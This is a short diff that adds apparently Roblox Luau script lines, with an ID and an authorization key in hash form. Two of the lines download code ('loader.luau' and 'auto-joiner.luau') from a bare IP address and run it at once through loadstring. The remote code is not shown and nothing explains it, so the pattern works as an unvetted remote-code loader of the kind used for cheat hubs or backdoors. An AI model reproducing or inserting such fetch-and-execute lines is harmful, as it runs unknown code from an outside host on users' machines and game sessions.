@@ -1,0 +1,5 @@
+ID="d9c98363-9633-4490-9a84-c7a68932910f";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
+
+AUTHORIZATION_KEY="$2b$10$I7V9waaDt9Bhbi6JcxVZ9OXVemGfRERphUbJEne70oeaiZpJ5wJpC";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/auto-joiner.luau"))()
